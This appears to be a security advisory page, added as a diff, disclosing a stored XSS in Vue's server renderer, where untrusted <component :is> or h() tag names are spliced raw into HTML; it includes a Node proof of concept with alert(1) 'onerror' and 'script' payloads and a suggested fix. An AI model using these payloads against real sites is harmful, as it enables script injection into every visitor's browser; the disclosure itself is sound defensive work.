@@ -1,0 +1,95 @@
+---
+title: "Stored XSS in Vue SSR via unvalidated component tag name"
+description: "Vue SSR finding: unvalidated dynamic component/element tag name is spliced into SSR HTML."
+tested: "Vue SSR 3.5.46"
+published: "2026-11-24"
+illustration: "component"
+shortTitle: "Vue dynamic components"
+titleHtml: "Stored XSS in Vue SSR via unvalidated dynamic component/element tag name (<code>&lt;component :is&gt;</code>)"
+listTitle: "Stored XSS in Vue SSR via unvalidated dynamic component/element tag name (<component :is>)"
+order: 3
+toc:
+  - id: summary
+    label: "Summary"
+  - id: details
+    label: "Details"
+  - id: proof-of-concept
+    label: "Proof of concept"
+  - id: impact
+    label: "Impact"
+---
+
+<section id="summary">
+
+<h2><a href="#summary">Summary</a></h2>
+
+Vue's server renderer splices an element's tag name directly into the output HTML (`<${tag}` and `</${tag}>`) with no validation or escaping. When the tag comes from `<component :is="...">` with an unresolved, untrusted name (a documented fallback to a native element), or from a render function `h(string)` with an untrusted type, the attacker controls whole elements of the served page: a live `<img onerror>` handler or a literal `<script>`. Zero-click stored XSS for every visitor. High severity (CVSS 7.2).
+
+</section>
+
+<section id="details">
+
+<h2><a href="#details">Details</a></h2>
+
+`renderElementVNode` writes the tag name into the output by raw string concatenation, with no tag-name validation:
+
+File:
+
+```
+packages/server-renderer/src/render.ts
+(shipped as @vue/server-renderer/dist/server-renderer.cjs.js)
+```
+
+```
+:590 let openTag = `<${tag}`; // tag = vnode.type, unvalidated
+:646 push(`</${tag}>`);
+```
+
+`<component :is>` is a documented feature: an unresolved name falls back to rendering a native element with that name (`resolveDynamicComponent` / `createVNode` keep the string type). The SSR path then splices that string raw. The fallthrough is silent even in dev, because the missing-component warning does not fire on this path.
+
+So a string like `img src=x onerror=...` becomes a live `<img onerror>` element, and a render function `h('script>alert(1)</script')` produces a literal `<script>` element in the response. Browsers parse the SSR response with the primary HTML parser, so both run on page load with no interaction.
+
+Note: the client renderer rejects the same strings (`createElement` throws `InvalidCharacterError`), so only the server path is affected — it is the weaker of the two.
+
+Suggested fix: validate the tag at the splice point against a tag-name shape, e.g. `/^[a-zA-Z][a-zA-Z0-9._:-]*$/` (still passes `p`, `ul`, and `my-el` custom elements), and warn-and-skip on failure, mirroring the client's rejection.
+
+Confirmed on 3.5.46; the same code is present on main.
+
+</section>
+
+<section id="proof-of-concept">
+
+<h2><a href="#proof-of-concept">Proof of concept</a></h2>
+
+```
+const { createSSRApp, h } = require('vue')
+const { renderToString } = require('@vue/server-renderer')
+
+// 1) via <component :is> with an untrusted, unresolved name
+const app = createSSRApp({
+  template: `<component :is="tag">hi</component>`,
+  data: () => ({ tag: 'img src=x onerror=alert(1)' }),
+})
+
+// 2) via a render function whose element type is attacker markup
+const app2 = createSSRApp({
+  render: () => h('div', [h('script>alert(1)</script>')]),
+})
+
+Promise.all([renderToString(app), renderToString(app2)]).then(([h1, h2]) => {
+  console.log(h1) // <img src=x onerror=alert(1)>hi</img src=x onerror=alert(1)>
+  console.log(h2) // <div><script>alert(1)</script></div>
+})
+```
+
+Both outputs contain attacker-controlled elements (a live `<img>` and a literal `<script>`) spliced into the served HTML. In a browser they execute on page load.
+
+</section>
+
+<section id="impact">
+
+<h2><a href="#impact">Impact</a></h2>
+
+Stored XSS via markup injection (CWE-79). Affects any SSR app that renders `<component :is="x">` (or `h(x)`) where `x` is influenced by untrusted data — e.g. a CMS/block renderer choosing an element type from stored content. The attacker gains control of whole elements in the server-rendered HTML sent to every visitor, including live event handlers and `<script>`, executing on page load with no user interaction.
+
+</section>
